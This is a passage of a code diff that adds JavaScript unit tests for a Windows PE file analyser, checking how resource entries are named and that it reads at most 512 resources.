+  const ps = members(f, 'resource').map(e => e.path).sort();
+  assert.deepEqual(plain(ps), ['[resource] RCDATA/a_b', '[resource] RCDATA/a_b (2)', '[resource] RCDATA/a_b (3)', '[resource] RCDATA/a_b (language 0407)', '[resource] RCDATA/x.exe']);
+  const x = members(f, 'resource').find(e => e.path.endsWith('x.exe'));
+  assert.equal(x.name, 'x_exe');
+});
+
+test('a directory of exactly 512 leaves was read whole', () => {
+  const names = [];
+  for (let i = 0; i < 512; i++) names.push({ name: i + 1, langs: [{ lang: 0, data: Buffer.from([i & 0xFF, 1, 2, 3]) }] });
+  let f = analyse(P.pe({ rsrc: P.resources([{ type: 2, names: names.slice(0, 256) }, { type: 3, names: names.slice(256) }]) }).bytes);
+  assert.deepEqual(plain(f.exeInfo.contents.limits), []);
+  f = analyse(P.pe({ rsrc: P.resources([{ type: 2, names: names.slice(0, 256) }, { type: 3, names: names.slice(256) }, { type: 4, names: [{ name: 1, langs: [{ lang: 0, data: Buffer.from('more') }] }] }]) }).bytes);
+  assert.match(f.exeInfo.contents.limits.join(' '), /the first 512 resources were read/);
+});
+
+// The data entries of a directory built by P.resources.
+function entries(b) {
+  const out = [];
+  const walk = (o, level) => {
+    const n = b.readUInt16LE(o + 12) + b.readUInt16LE(o + 14);
+    for (let i = 0; i < n; i++) {
+      const d = b.readUInt32LE(o + 20 + 8 * i);
+      if (d & 0x80000000) { if (level < 2) walk(d & 0x7FFFFFFF, level + 1); } else out.push(d);
+    }
+  };
+  walk(0, 0);
+  return out;
+}
+
+void L;
